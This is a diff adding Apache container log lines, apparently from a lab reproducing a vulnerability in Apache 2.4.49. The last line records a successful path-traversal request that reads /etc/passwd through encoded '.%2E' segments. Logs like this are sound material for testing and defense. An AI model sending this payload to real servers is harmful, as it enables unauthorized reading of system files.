@@ -1,0 +1,7 @@
+acme-apache-cve  | AH00558: httpd: Could not reliably determine the server's fully qualified domain name, using 172.18.0.2. Set the 'ServerName' directive globally to suppress this message
+acme-apache-cve  | AH00558: httpd: Could not reliably determine the server's fully qualified domain name, using 172.18.0.2. Set the 'ServerName' directive globally to suppress this message
+acme-apache-cve  | [Fri Dec 11 15:29:35.252357 2026] [mpm_event:notice] [pid 1:tid 134412864545920] AH00489: Apache/2.4.49 (Unix) configured -- resuming normal operations
+acme-apache-cve  | [Fri Dec 11 15:29:35.252512 2026] [core:notice] [pid 1:tid 134412864545920] AH00094: Command line: 'httpd -D FOREGROUND'
+acme-apache-cve  | 172.18.0.1 - - [11/Dec/2026:15:29:41 +0000] "HEAD / HTTP/1.1" 200 -
+acme-apache-cve  | 172.18.0.1 - - [11/Dec/2026:15:29:42 +0000] "GET /etc/passwd HTTP/1.1" 404 196
+acme-apache-cve  | 172.18.0.1 - - [11/Dec/2026:15:29:42 +0000] "GET /icons/.%2E/.%2E/.%2E/.%2E/etc/passwd HTTP/1.1" 200 926
